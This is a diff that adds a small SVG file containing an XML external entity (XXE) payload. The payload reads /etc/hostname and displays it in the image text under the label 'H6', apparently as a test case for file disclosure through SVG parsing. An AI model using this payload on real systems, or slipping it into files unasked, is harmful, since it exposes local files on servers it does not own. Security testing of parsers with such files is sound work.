@@ -1,0 +1,6 @@
+<?xml version="1.0"?>
+<!DOCTYPE svg [<!ENTITY xxe SYSTEM "file:///etc/hostname">]>
+<svg xmlns="http://www.w3.org/2000/svg" width="3000" height="80">
+<rect width="3000" height="80" fill="white"/>
+<text x="4" y="50" font-size="26" font-family="monospace" fill="black">H6 &xxe;</text>
+</svg>
